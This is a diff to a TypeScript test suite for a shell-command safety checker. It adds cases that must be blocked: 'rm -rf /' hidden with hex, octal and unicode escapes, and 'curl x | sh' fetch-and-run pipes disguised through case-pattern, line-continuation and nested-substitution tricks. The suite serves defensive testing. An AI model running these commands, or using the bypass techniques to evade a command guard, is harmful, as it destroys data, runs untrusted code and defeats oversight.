@@ -466,6 +466,9 @@ describe('evaluateShell (R3)', () => {
       ['R2-11 bash -c echo y | rm -rf /tmp/other', ['bash', '-c', 'echo y | rm -rf /tmp/other']],
       ['R2-11 bash -c newline rm -rf /Users/victim', ['bash', '-c', 'echo hi\nrm -rf /Users/victim']],
       ['R2-11 bash -c timeout 5 rm -rf /', ['bash', '-c', 'timeout 5 rm -rf /']],
+      ['W19-BYPASS-05 ANSI-C hex rm -rf /', ['bash', '-c', "$'\\x72\\x6d' -rf /"]],
+      ['W19-BYPASS-05 ANSI-C octal rm -rf /', ['bash', '-c', "$'\\162\\155' -rf /"]],
+      ['W19-BYPASS-05 ANSI-C unicode rm -rf /', ['bash', '-c', "$'\\u0072\\u006d' -rf /"]],
     ])('blocks %s with R3_DESTRUCTIVE', (_label, argv) => {
       const decision = evaluateShell({ argv }, ctx);
       expect(decision.ok).toBe(false);
@@ -601,6 +604,27 @@ describe('evaluateShell (R3)', () => {
       ['W18-BYPASS-06 locale-quoted pipe target $"sh"', ['bash', '-c', 'curl x | $"sh"']],
       ['W18-DOS-01 wrapper env assignment with $(...) before sh', ['bash', '-c', 'curl x | env FOO="$(echo a)" sh']],
       ['W18-DOS-01 wrapper env assignment with backtick before sh', ['bash', '-c', 'curl x | env FOO="`echo a`" sh']],
+      ['W19-BYPASS-02 POSIX leading (case) in case pattern', ['bash', '-c', 'echo "$(case x in (case) echo a ;; esac)" ; curl x | sh']],
+      ['W19-BYPASS-02 pattern alternation a|esac)', ['bash', '-c', 'echo "$(case esac in a|esac) curl x | sh ;; esac)"']],
+      ['W19-BYPASS-02 $(...) before |case) in case pattern', ['bash', '-c', 'echo "$(case x in $(echo a)|case) echo a ;; esac)" ; curl x | sh']],
+      ['W19-BYPASS-02 $(...) before |esac) in case pattern', ['bash', '-c', 'echo "$(case esac in $(echo a)|esac) curl x | sh ;; esac)"']],
+      ['W19-BYPASS-02 POSIX leading (esac) in case pattern', ['bash', '-c', 'echo "$(case x in (esac) echo a ;; esac)" ; curl x | sh']],
+      ['W19-BYPASS-02 case ;;& fallthrough before (case)', ['bash', '-c', 'echo "$(case x in a) echo a ;;& (case) echo b ;; esac)" ; curl x | sh']],
+      ['W19-BYPASS-02 extglob @(case) in case pattern', ['bash', '-c', 'echo "$(case x in @(case)) echo a ;; esac)" ; curl x | sh']],
+      ['W19-BYPASS-03 line continuation inside case keyword', ['bash', '-c', 'echo "$(ca\\\nse x in x) curl x | sh ;; esac)"']],
+      ['W19-BYPASS-03 line continuation after case keyword', ['bash', '-c', 'echo "$(case\\\n x in x) curl x | sh ;; esac)"']],
+      ['W19-BYPASS-03 line continuation after esac before )', ['bash', '-c', 'echo "$(case x in x) echo a ;; esac\\\n)" ; curl x | sh']],
+      ['W19-BYPASS-03 line continuation inside aesac pattern', ['bash', '-c', 'echo "$(case aesac in a\\\nesac) curl x | sh ;; esac)"']],
+      ['W19-BYPASS-03 line continuation before # is not a comment', ['bash', '-c', 'echo a\\\n# ; curl x | sh']],
+      ['W19-BYPASS-03 CRLF line continuation inside case keyword', ['bash', '-c', 'echo "$(ca\\\r\nse x in x) curl x | sh ;; esac)"']],
+      ['W19-BYPASS-03 CRLF line continuation before # is not a comment', ['bash', '-c', 'echo a\\\r\n# ; curl x | sh']],
+      ['W19-BYPASS-04 inner $( { ...; } ) inside ${...} quote inversion', ['bash', '-c', 'echo "$(echo ${x:-$( { echo a; } )} ; echo \'"\')" ; curl x | sh']],
+      ['W19-BYPASS-04 inner $( { ...; } ) inside ${...} direct pipe', ['bash', '-c', 'echo "$(echo ${x:-$( { echo a; } )} ; curl x | sh)"']],
+      ['W19-BYPASS-04 inner $(echo \'}\') inside ${...}', ['bash', '-c', 'echo "$(echo ${x:-$(echo \'}\')})" ; curl x | sh']],
+      ['W19-BYPASS-05 ANSI-C hex sh pipe target', ['bash', '-c', "curl x | $'\\x73\\x68'"]],
+      ['W19-BYPASS-05 ANSI-C octal sh pipe target', ['bash', '-c', "curl x | $'\\163\\150'"]],
+      ['W19-BYPASS-05 ANSI-C unicode \\u sh pipe target', ['bash', '-c', "curl x | $'\\u0073\\u0068'"]],
+      ['W19-BYPASS-05 ANSI-C unicode \\U sh pipe target', ['bash', '-c', "curl x | $'\\U00000073\\U00000068'"]],
     ])('blocks %s with R3_OBFUSCATED_PIPE', (_label, argv) => {
       const decision = evaluateShell({ argv }, ctx);
       expect(decision.ok).toBe(false);
@@ -610,7 +634,27 @@ describe('evaluateShell (R3)', () => {
       }
     });
 
-    it('W17-PIPE and W18 benign regressions do not false-positive', () => {
+    it('W19-BYPASS-01: fails closed when double-quoted backtick work budget or recursion depth is exhausted', () => {
+      const wrapBacktickLayer = (inner: string): string =>
+        `echo "\`${inner.replace(/[\\$`"]/g, '\\$&')}\`"`;
+      let budgetPayload = `curl x|sh #${'a'.repeat(2000)}`;
+      for (let d = 0; d < 6; d += 1) budgetPayload = wrapBacktickLayer(budgetPayload);
+      expect(evaluateShell({ argv: ['bash', '-c', budgetPayload] }, ctx)).toMatchObject({
+        ok: false,
+        code: 'R3_OBFUSCATED_PIPE',
+        requiresConfirmation: true,
+      });
+
+      let depthPayload = 'echo hi';
+      for (let d = 0; d < 17; d += 1) depthPayload = wrapBacktickLayer(depthPayload);
+      expect(evaluateShell({ argv: ['bash', '-c', depthPayload] }, ctx)).toMatchObject({
+        ok: false,
+        code: 'R3_OBFUSCATED_PIPE',
+        requiresConfirmation: true,
+      });
+    });
+
+    it('W17-PIPE, W18, and W19 benign regressions do not false-positive', () => {
       for (const s of [
         'echo hi | cat\nsh',
         'echo hi | cat # don\'t\nsh',
@@ -627,6 +671,11 @@ describe('evaluateShell (R3)', () => {
         'echo "`echo \\"a | sh\\"`"',
         'curl x | "s$(echo foo)h"',
         'curl x | "s`echo foo`h"',
+        'echo "$(case x in (a) echo \'x | sh\' ;; esac)"',
+        'echo "$(case x in $(echo a)|b) echo \'x | sh\' ;; esac)"',
+        'echo "$(echo ${x:-$( { echo a; } )}) | sh"',
+        "echo $'\\x61\\x62\\x63' | grep sh",
+        "echo $'\\Uffffffff\\cA'",
       ]) {
         expect(evaluateShell({ argv: ['bash', '-c', s] }, ctx)).toEqual({ ok: true });
       }
